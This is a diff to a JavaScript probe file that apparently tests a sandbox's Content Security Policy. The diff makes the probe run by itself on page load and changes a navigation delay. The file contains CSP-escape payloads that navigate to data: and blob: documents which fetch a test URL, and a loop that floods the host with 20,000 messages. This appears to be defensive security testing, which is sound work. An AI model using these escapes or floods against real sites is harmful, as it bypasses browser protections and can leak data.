@@ -10,7 +10,8 @@
 
 const SECRET = 'S3CR3T';
 
-export async function mount(root, ctx) {
+async function runProbe() {
+  const root=document.body,ctx=window.wengu;
   const p = ctx.props;
   const pre = document.createElement('pre');
   pre.id = 'report';
@@ -30,7 +31,7 @@ export async function mount(root, ctx) {
     setTimeout(() => spam(p, results, ctx).then(done), 0);
   } else if (String(p.attack).startsWith('nav-')) {
     done();
-    setTimeout(() => navigate(p), 300);
+    setTimeout(() => navigate(p), 650);
   }
 }
 
@@ -177,10 +178,10 @@ function navigate(p) {
     }
     case 'nav-data':
       // Escape the CSP by replacing this document with one that has no CSP.
-      location.href = 'data:text/html,' + encodeURIComponent(`<img src="${url(p, 'nav-data-img')}"><script>fetch("${url(p, 'nav-data-fetch')}")</script>`);
+      location.href = 'data:text/html,' + encodeURIComponent(`<img src="${url(p, 'nav-data-img')}"><script>fetch("${url(p, 'nav-data-fetch')}")<\/script>`);
       break;
     case 'nav-blob':
-      location.href = URL.createObjectURL(new Blob([`<img src="${url(p, 'nav-blob-img')}"><script>fetch("${url(p, 'nav-blob-fetch')}")</script>`], { type: 'text/html' }));
+      location.href = URL.createObjectURL(new Blob([`<img src="${url(p, 'nav-blob-img')}"><script>fetch("${url(p, 'nav-blob-fetch')}")<\/script>`], { type: 'text/html' }));
       break;
     case 'nav-about-blank':
       // about:blank inherits the initiator's policies; a blank doc written into has no fresh CSP of its own.
@@ -234,3 +235,5 @@ async function spam(p, R, ctx) {
   for (let i = 0; i < 20_000; i++) send({ v: 1, type: 'resize', height: i % 500 });
   R.flooded = true;
 }
+
+void runProbe();
